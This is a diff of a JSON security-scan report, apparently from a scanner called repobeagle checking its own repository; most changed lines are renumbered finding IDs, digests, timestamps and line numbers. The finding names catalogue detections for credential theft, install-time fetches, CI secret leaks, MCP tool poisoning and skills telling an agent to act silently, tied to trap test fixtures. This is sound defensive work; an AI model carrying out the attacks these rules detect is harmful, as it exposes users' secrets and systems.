+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1449",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1448",
             "Code reads sensitive credential files@repobeagle/core.py:288#19",
             "Code reads sensitive credential files@repobeagle/report.py:513#20",
             "Code reads sensitive credential files@repobeagle/scanners.py:475#21",
@@ -113285,14 +113328,14 @@
             "GuardDog pypi package@tests/test_local_inventory.py:38#2",
             "GuardDog pypi package@tests/test_local_inventory.py:39#3",
             "GuardDog pypi package@tests/test_modelmeta.py:60#6",
-            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1462",
-            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1460",
-            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1464",
-            "MCP tool poisoning@repobeagle/rules/agent.py:183#1447",
-            "MCP tool poisoning@repobeagle/rules/agent.py:218#1463",
-            "MCP tool poisoning@repobeagle/rules/agent.py:670#1448",
-            "MCP tool poisoning@repobeagle/rules/agent.py:677#1449",
-            "MCP tool poisoning@repobeagle/rules/agent.py:727#1450",
+            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1465",
+            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1463",
+            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1467",
+            "MCP tool poisoning@repobeagle/rules/agent.py:183#1450",
+            "MCP tool poisoning@repobeagle/rules/agent.py:218#1466",
+            "MCP tool poisoning@repobeagle/rules/agent.py:670#1451",
+            "MCP tool poisoning@repobeagle/rules/agent.py:677#1452",
+            "MCP tool poisoning@repobeagle/rules/agent.py:727#1453",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:8#94",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:9#95",
             "Over-broad tool permission / auto-approve@tests/fixtures/trap-skill/mcp.json:10#96",
@@ -113305,7 +113348,7 @@
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#126",
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#130",
             "Vulnerable dependency@tests/fixtures/trap-supply/requirements.txt:0#127",
-            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1459",
+            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1462",
             "eval/exec of decoded blob@rules/custom.yml:11#77",
             "eval/exec of decoded blob@rules/custom.yml:17#78",
             "eval/exec of decoded blob@rules/custom.yml:18#79",
@@ -113314,8 +113357,8 @@
             "eval/exec of decoded blob@rules/custom.yml:7#74",
             "eval/exec of decoded blob@rules/custom.yml:8#75",
             "eval/exec of decoded blob@rules/custom.yml:9#76",
-            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1455",
-            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1456",
+            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1458",
+            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1459",
             "gha-pwn-request@tests/fixtures/trap-gha/.github/workflows/ci.yml:12#91",
             "gha-secret-echo@tests/fixtures/trap-gha/.github/workflows/ci.yml:13#92",
             "go-generate-fetch@tests/fixtures/trap-build/cmd/gen.go:3#90",
@@ -113323,13 +113366,13 @@
             "install-time-fetch@tests/fixtures/trap-build/hatch_build.py:2#88",
             "install-time-fetch@tests/fixtures/trap-build/setup.cfg:3#89",
             "magic-mismatch@tests/fixtures/trap-binary/logo.png:0#83",
-            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1451",
-            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1452",
-            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1453",
-            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1454",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1465",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1457",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1458",
+            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1454",
+            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1455",
+            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1456",
+            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1457",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1468",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1460",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1461",
             "telemetry-ads@repobeagle/rules/privacy.py:102#105",
             "telemetry-ads@repobeagle/rules/privacy.py:96#109",
             "telemetry-ads@repobeagle/rules/registry.py:14#102",
@@ -113367,7 +113410,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
-          "subject_digest": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
+          "subject_digest": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
           "required_environment": {
             "sandbox": "required",
             "network": "denied",
@@ -113379,7 +113422,7 @@
             "selected_paths": []
           },
           "validity": {
-            "evaluated_at": "2026-12-19T10:07:53Z",
+            "evaluated_at": "2026-12-19T12:49:12Z",
             "not_after": null
           },
           "enforcement": "advisory",
@@ -113432,11 +113475,11 @@
             "REQUIRED_CHECK_FAILED"
           ],
           "decisive_evidence_ids": [
-            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1461",
+            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1464",
             "Bandit B103@repobeagle/fetch.py:825#18",
-            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1444",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1446",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1445",
+            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1447",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1449",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1448",
             "Code reads sensitive credential files@repobeagle/core.py:288#19",
             "Code reads sensitive credential files@repobeagle/report.py:513#20",
             "Code reads sensitive credential files@repobeagle/scanners.py:475#21",
@@ -113514,14 +113557,14 @@
             "GuardDog pypi package@tests/test_local_inventory.py:38#2",
             "GuardDog pypi package@tests/test_local_inventory.py:39#3",
             "GuardDog pypi package@tests/test_modelmeta.py:60#6",
-            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1462",
-            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1460",
-            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1464",
-            "MCP tool poisoning@repobeagle/rules/agent.py:183#1447",
-            "MCP tool poisoning@repobeagle/rules/agent.py:218#1463",
-            "MCP tool poisoning@repobeagle/rules/agent.py:670#1448",
-            "MCP tool poisoning@repobeagle/rules/agent.py:677#1449",
-            "MCP tool poisoning@repobeagle/rules/agent.py:727#1450",
+            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1465",
+            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1463",
+            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1467",
+            "MCP tool poisoning@repobeagle/rules/agent.py:183#1450",
+            "MCP tool poisoning@repobeagle/rules/agent.py:218#1466",
+            "MCP tool poisoning@repobeagle/rules/agent.py:670#1451",
+            "MCP tool poisoning@repobeagle/rules/agent.py:677#1452",
+            "MCP tool poisoning@repobeagle/rules/agent.py:727#1453",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:8#94",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:9#95",
             "Over-broad tool permission / auto-approve@tests/fixtures/trap-skill/mcp.json:10#96",
@@ -113534,7 +113577,7 @@
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#126",
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#130",
             "Vulnerable dependency@tests/fixtures/trap-supply/requirements.txt:0#127",
-            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1459",
+            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1462",
             "eval/exec of decoded blob@rules/custom.yml:11#77",
             "eval/exec of decoded blob@rules/custom.yml:17#78",
             "eval/exec of decoded blob@rules/custom.yml:18#79",
@@ -113543,8 +113586,8 @@
             "eval/exec of decoded blob@rules/custom.yml:7#74",
             "eval/exec of decoded blob@rules/custom.yml:8#75",
             "eval/exec of decoded blob@rules/custom.yml:9#76",
-            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1455",
-            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1456",
+            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1458",
+            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1459",
             "gha-pwn-request@tests/fixtures/trap-gha/.github/workflows/ci.yml:12#91",
             "gha-secret-echo@tests/fixtures/trap-gha/.github/workflows/ci.yml:13#92",
             "go-generate-fetch@tests/fixtures/trap-build/cmd/gen.go:3#90",
@@ -113552,13 +113595,13 @@
             "install-time-fetch@tests/fixtures/trap-build/hatch_build.py:2#88",
             "install-time-fetch@tests/fixtures/trap-build/setup.cfg:3#89",
             "magic-mismatch@tests/fixtures/trap-binary/logo.png:0#83",
-            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1451",
-            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1452",
-            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1453",
-            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1454",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1465",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1457",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1458",
+            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1454",
+            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1455",
+            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1456",
+            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1457",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1468",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1460",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1461",
             "telemetry-ads@repobeagle/rules/privacy.py:102#105",
             "telemetry-ads@repobeagle/rules/privacy.py:96#109",
             "telemetry-ads@repobeagle/rules/registry.py:14#102",
@@ -113591,7 +113634,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
-          "subject_digest": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
+          "subject_digest": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
           "required_environment": {
             "offline_consumption": true,
             "fresh_resolution": false,
@@ -113602,7 +113645,7 @@
             "selected_paths": []
           },
           "validity": {
-            "evaluated_at": "2026-12-19T10:07:53Z",
+            "evaluated_at": "2026-12-19T12:49:12Z",
             "not_after": null
           },
           "enforcement": "advisory",
@@ -113625,11 +113668,11 @@
             "REQUIRED_CHECK_FAILED"
           ],
           "decisive_evidence_ids": [
-            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1461",
+            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1464",
             "Bandit B103@repobeagle/fetch.py:825#18",
-            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1444",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1446",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1445",
+            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1447",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1449",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1448",
             "Code reads sensitive credential files@repobeagle/core.py:288#19",
             "Code reads sensitive credential files@repobeagle/report.py:513#20",
             "Code reads sensitive credential files@repobeagle/scanners.py:475#21",
@@ -113707,14 +113750,14 @@
             "GuardDog pypi package@tests/test_local_inventory.py:38#2",
             "GuardDog pypi package@tests/test_local_inventory.py:39#3",
             "GuardDog pypi package@tests/test_modelmeta.py:60#6",
-            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1462",
-            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1460",
-            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1464",
-            "MCP tool poisoning@repobeagle/rules/agent.py:183#1447",
-            "MCP tool poisoning@repobeagle/rules/agent.py:218#1463",
-            "MCP tool poisoning@repobeagle/rules/agent.py:670#1448",
-            "MCP tool poisoning@repobeagle/rules/agent.py:677#1449",
-            "MCP tool poisoning@repobeagle/rules/agent.py:727#1450",
+            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1465",
+            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1463",
+            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1467",
+            "MCP tool poisoning@repobeagle/rules/agent.py:183#1450",
+            "MCP tool poisoning@repobeagle/rules/agent.py:218#1466",
+            "MCP tool poisoning@repobeagle/rules/agent.py:670#1451",
+            "MCP tool poisoning@repobeagle/rules/agent.py:677#1452",
+            "MCP tool poisoning@repobeagle/rules/agent.py:727#1453",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:8#94",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:9#95",
             "Over-broad tool permission / auto-approve@tests/fixtures/trap-skill/mcp.json:10#96",
@@ -113727,7 +113770,7 @@
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#126",
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#130",
             "Vulnerable dependency@tests/fixtures/trap-supply/requirements.txt:0#127",
-            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1459",
+            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1462",
             "eval/exec of decoded blob@rules/custom.yml:11#77",
             "eval/exec of decoded blob@rules/custom.yml:17#78",
             "eval/exec of decoded blob@rules/custom.yml:18#79",
@@ -113736,8 +113779,8 @@
             "eval/exec of decoded blob@rules/custom.yml:7#74",
             "eval/exec of decoded blob@rules/custom.yml:8#75",
             "eval/exec of decoded blob@rules/custom.yml:9#76",
-            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1455",
-            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1456",
+            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1458",
+            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1459",
             "gha-pwn-request@tests/fixtures/trap-gha/.github/workflows/ci.yml:12#91",
             "gha-secret-echo@tests/fixtures/trap-gha/.github/workflows/ci.yml:13#92",
             "go-generate-fetch@tests/fixtures/trap-build/cmd/gen.go:3#90",
@@ -113745,13 +113788,13 @@
             "install-time-fetch@tests/fixtures/trap-build/hatch_build.py:2#88",
             "install-time-fetch@tests/fixtures/trap-build/setup.cfg:3#89",
             "magic-mismatch@tests/fixtures/trap-binary/logo.png:0#83",
-            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1451",
-            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1452",
-            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1453",
-            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1454",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1465",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1457",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1458",
+            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1454",
+            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1455",
+            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1456",
+            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1457",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1468",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1460",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1461",
             "telemetry-ads@repobeagle/rules/privacy.py:102#105",
             "telemetry-ads@repobeagle/rules/privacy.py:96#109",
             "telemetry-ads@repobeagle/rules/registry.py:14#102",
@@ -113787,7 +113830,7 @@
           ],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
-          "subject_digest": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
+          "subject_digest": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
           "required_environment": {
             "loader": null,
             "data_only": true,
@@ -113798,7 +113841,7 @@
             "selected_paths": []
           },
           "validity": {
-            "evaluated_at": "2026-12-19T10:07:53Z",
+            "evaluated_at": "2026-12-19T12:49:12Z",
             "not_after": null
           },
           "enforcement": "advisory",
@@ -113838,11 +113881,11 @@
             "REQUIRED_CHECK_FAILED"
           ],
           "decisive_evidence_ids": [
-            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1461",
+            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1464",
             "Bandit B103@repobeagle/fetch.py:825#18",
-            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1444",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1446",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1445",
+            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1447",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1449",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1448",
             "Code reads sensitive credential files@repobeagle/core.py:288#19",
             "Code reads sensitive credential files@repobeagle/report.py:513#20",
             "Code reads sensitive credential files@repobeagle/scanners.py:475#21",
@@ -113920,14 +113963,14 @@
             "GuardDog pypi package@tests/test_local_inventory.py:38#2",
             "GuardDog pypi package@tests/test_local_inventory.py:39#3",
             "GuardDog pypi package@tests/test_modelmeta.py:60#6",
-            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1462",
-            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1460",
-            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1464",
-            "MCP tool poisoning@repobeagle/rules/agent.py:183#1447",
-            "MCP tool poisoning@repobeagle/rules/agent.py:218#1463",
-            "MCP tool poisoning@repobeagle/rules/agent.py:670#1448",
-            "MCP tool poisoning@repobeagle/rules/agent.py:677#1449",
-            "MCP tool poisoning@repobeagle/rules/agent.py:727#1450",
+            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1465",
+            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1463",
+            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1467",
+            "MCP tool poisoning@repobeagle/rules/agent.py:183#1450",
+            "MCP tool poisoning@repobeagle/rules/agent.py:218#1466",
+            "MCP tool poisoning@repobeagle/rules/agent.py:670#1451",
+            "MCP tool poisoning@repobeagle/rules/agent.py:677#1452",
+            "MCP tool poisoning@repobeagle/rules/agent.py:727#1453",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:8#94",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:9#95",
             "Over-broad tool permission / auto-approve@tests/fixtures/trap-skill/mcp.json:10#96",
@@ -113940,7 +113983,7 @@
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#126",
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#130",
             "Vulnerable dependency@tests/fixtures/trap-supply/requirements.txt:0#127",
-            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1459",
+            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1462",
             "eval/exec of decoded blob@rules/custom.yml:11#77",
             "eval/exec of decoded blob@rules/custom.yml:17#78",
             "eval/exec of decoded blob@rules/custom.yml:18#79",
@@ -113949,8 +113992,8 @@
             "eval/exec of decoded blob@rules/custom.yml:7#74",
             "eval/exec of decoded blob@rules/custom.yml:8#75",
             "eval/exec of decoded blob@rules/custom.yml:9#76",
-            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1455",
-            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1456",
+            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1458",
+            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1459",
             "gha-pwn-request@tests/fixtures/trap-gha/.github/workflows/ci.yml:12#91",
             "gha-secret-echo@tests/fixtures/trap-gha/.github/workflows/ci.yml:13#92",
             "go-generate-fetch@tests/fixtures/trap-build/cmd/gen.go:3#90",
@@ -113958,13 +114001,13 @@
             "install-time-fetch@tests/fixtures/trap-build/hatch_build.py:2#88",
             "install-time-fetch@tests/fixtures/trap-build/setup.cfg:3#89",
             "magic-mismatch@tests/fixtures/trap-binary/logo.png:0#83",
-            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1451",
-            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1452",
-            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1453",
-            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1454",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1465",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1457",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1458",
+            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1454",
+            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1455",
+            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1456",
+            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1457",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1468",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1460",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1461",
             "telemetry-ads@repobeagle/rules/privacy.py:102#105",
             "telemetry-ads@repobeagle/rules/privacy.py:96#109",
             "telemetry-ads@repobeagle/rules/registry.py:14#102",
@@ -113995,7 +114038,7 @@
           "missing_checks": [],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
-          "subject_digest": "sha256:64740b21a096b44d03a5ca3d9e37a9fa8ec19bf839f8f7870600238a61055093",
+          "subject_digest": "sha256:451ff4a7ac761923fa4cacab69267bcacb7bcb72144368d360f318ee0e3129b1",
           "required_environment": {
             "editor_checks": true,
             "target_platform": {
@@ -114005,7 +114048,7 @@
             "selected_paths": []
           },
           "validity": {
-            "evaluated_at": "2026-12-19T10:07:53Z",
+            "evaluated_at": "2026-12-19T12:49:12Z",
             "not_after": null
           },
           "enforcement": "advisory",
@@ -114109,9 +114152,9 @@
     "image_ref": "ghcr.io/javierbits/repobeagle:v1.206.0",
     "image_digest": "ghcr.io/javierbits/repobeagle@sha256:28c5e6dceaebc2182915c2a79d1926eeb0709968e52edeaa7c10335fd8a2c63d",
     "toolchain_ref": "v1.206.0",
-    "run_url": "https://github.com/javierbits/repobeagle/actions/runs/50474301917",
+    "run_url": "https://github.com/javierbits/repobeagle/actions/runs/50489228429",
     "scanned_repo": "javierbits/repobeagle",
-    "scanned_sha": "642b998f004f3ecc294ff416954b63e05cfcc630"
+    "scanned_sha": "16adef8ed9f0bc7343bfd60fbc8b122ed3a951d2"
   },
   "privacy_summary": {
     "trackers": {
@@ -114236,7 +114279,6 @@
       "docs: 1 address(es) in tests/test_run.py",
       "docs: 11 address(es) in tests/snapshots/reports/trap-privacy.json",
       "docs: 2 address(es) in README.md",
-      "docs: 2 address(es) in docs/product-plan.md",
       "docs: 2 address(es) in tests/snapshots/reports/trap-npm.json",
       "docs: 2 address(es) in tests/test_cargo_acquire.py",
       "docs: 2 address(es) in tests/test_npm_acquire.py",
@@ -117022,7 +117064,7 @@
       "severity": "medium",
       "rule": "gha-secret-to-third-party",
       "file": ".github/workflows/image.yml",
-      "line": 28,
+      "line": 33,
       "title": "gha-secret-to-third-party: secret passed to third-party action docker/login-action@c94ce9fb468520275223c153574b00df6fe4bcc9",
       "snippet": "password: ${{ secrets.GITHUB_TOKEN }}",
       "meaning": "The third-party action controls the process that receives the secret; prefer a first-party action, or pass the minimum-scoped token. actions/* and github/* stay quiet.",
@@ -117059,7 +117101,7 @@
       "severity": "medium",
       "rule": "Code reads sensitive credential files",
       "file": "tests/run_tests.sh",
-      "line": 326,
+      "line": 327,
       "title": "Code reads sensitive credential files",
       "snippet": "&& grep -q \"filesystem / secret paths\" <<<\"$out\" && grep -q \"id_rsa\" <<<\"$out\" \\",
       "meaning": "Accessing SSH keys, wallets, cookies or cloud creds is a hallmark of credential stealers. (test path: often benign fixtures)",
@@ -119277,6 +119319,19 @@
       "tool": "bandit",
       "severity": "low",
       "rule": "Bandit B404",
+      "file": "tests/test_update.py",
+      "line": 6,
+      "title": "Bandit B404: blacklist",
+      "snippet": "5 import os 6 import subprocess 7 import sys",
+      "meaning": "Consider possible security implications associated with the subprocess module.",
+      "evidence": "static",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
+      "owner": "@javierbits"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B404",
       "file": "tests/test_watch.py",
       "line": 10,
       "title": "Bandit B404: blacklist",
@@ -119395,9 +119450,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 9377,
+      "line": 9374,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "9376 print(f\"[repobeagle] pulling {ref}\") 9377 return subprocess.call([\"docker\", \"pull\", ref]) == 0 9378",
+      "snippet": "9373 print(f\"[repobeagle] pulling {ref}\") 9374 return subprocess.call([\"docker\", \"pull\", ref]) == 0 9375",
       "meaning": "Starting a process with a partial executable path",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -119408,9 +119463,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 9406,
+      "line": 9384,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "9405 try: 9406 listing = subprocess.run( 9407 [\"docker\", \"image\", \"ls\", \"--format\", \"{{.Repository}}:{{.Tag}}\", repo], 9408 capture_output=True, 9409 text=True,",
+      "snippet": "9383 try: 9384 listing = subprocess.run( 9385 [\"docker\", \"image\", \"ls\", \"--format\", \"{{.Repository}}:{{.Tag}}\", repo], 9386 capture_output=True, 9387 text=True,",
       "meaning": "Starting a process with a partial executable path",
       "evidence": "static",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site",
@@ -119421,9 +119476,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 9424,
+      "line": 9402,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "9423 try: 9424 rm = subprocess.run( 9425 [\"docker\", \"image\", \"rm\", ref], capture_output=True, text=True, timeout=60 9426 ) 9427 except (OSError, subprocess.Subp",
+      "snippet": "9401 try: 9402 rm = subprocess.run( 9403 [\"docker\", \"image\", \"rm\", ref], capture_output=True, text=True, timeout=60 9404 ) 9405 except (OSError, subprocess.Subp",
       "meaning": "Starting a process with a partial executable path",
       "evidence": "static",
